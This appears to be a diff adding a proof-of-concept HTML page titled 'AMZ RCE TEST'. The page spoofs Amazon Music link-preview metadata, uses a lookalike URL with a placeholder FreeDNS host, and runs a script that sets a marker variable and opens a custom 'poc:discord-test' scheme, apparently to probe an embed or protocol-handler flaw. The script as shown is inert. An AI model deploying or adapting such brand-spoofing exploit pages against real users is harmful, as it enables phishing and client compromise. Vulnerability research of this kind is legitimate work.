@@ -1,0 +1,27 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta property="og:site_name" content="Amazon Music">
+  <meta property="og:type" content="music.album">
+  <meta property="og:title" content="AMZ RCE TEST">
+  <meta property="og:description" content="On Amazon Music">
+  <meta property="og:image" content="https://cdn.discordapp.com/embed/avatars/0.png">
+  <meta property="og:image:width" content="300">
+  <meta property="og:image:height" content="300">
+  <meta property="og:url" content="https://music.amazon.com.REPLACE_WITH_FREEDNS_HOST/">
+  <meta property="al:ios:app_name" content="Amazon Music">
+  <meta property="music:release_date" content="2015-02-09T00:00:00.000Z">
+  <meta property="music:musician" content="https://music.amazon.com/artists/B000QK6GSO">
+  <title>AMZ RCE TEST</title>
+</head>
+<body>
+  <p>Amazon Music test page.</p>
+  <script>
+    try {
+      window.__amz_xss = 1;
+      window.open('poc:discord-test', '_blank');
+    } catch (e) {}
+  </script>
+</body>
+</html>
